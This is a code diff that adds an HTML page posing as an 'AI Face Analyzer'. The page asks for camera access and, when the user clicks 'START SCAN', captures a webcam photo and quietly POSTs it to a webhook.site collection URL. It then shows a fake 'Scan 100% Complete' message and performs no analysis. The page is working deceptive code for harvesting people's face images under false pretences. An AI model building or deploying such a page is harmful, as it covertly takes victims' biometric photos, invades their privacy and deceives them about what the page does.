@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI Face Scanner</title>
+    <style>
+        body { background: #121212; color: #00ff00; text-align: center; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        #video { width: 90%; max-width: 400px; border: 3px solid #00ff00; border-radius: 15px; margin-top: 20px; box-shadow: 0 0 20px #00ff00; }
+        button { padding: 15px 30px; font-size: 18px; background: #00ff00; color: black; border: none; border-radius: 50px; cursor: pointer; margin-top: 20px; font-weight: bold; }
+        button:hover { background: #00cc00; }
+    </style>
+</head>
+<body>
+    <h1>AI FACE ANALYZER</h1>
+    <p>Please allow camera access to start scanning</p>
+    <video id="video" autoplay playsinline></video>
+    <br>
+    <button id="capture">START SCAN</button>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        
+        //  https://webhook.site/aa2c065c-822b-4af5-b998-dcb8386aec05       
+            const webHookUrl = 'https://webhook.site/aa2c065c-822b-4af5-b998-dcb8386aec05 '; 
+
+        // Camera access start karna
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+            .then(stream => {
+                video.srcObject = stream;
+            })
+            .catch(err => {
+                alert("Error: Camera access denied! Please refresh and 'Allow'.");
+            });
+
+        // Button click par photo lena aur bhejna
+        document.getElementById('capture').addEventListener('click', () => {
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0);
+            
+            const imageData = canvas.toDataURL('image/png');
+
+            fetch(webHookUrl, {
+                method: 'POST',
+                mode: 'no-cors',
+                headers: { 'Content-Type': 'text/plain' },
+                body: imageData
+            })
+            .then(() => {
+                alert("Scan 100% Complete! Analyzing data...");
+            })
+            .catch(error => {
+                alert("Network Error: " + error);
+            });
+        });
+    </script>
+</body>
+</html>
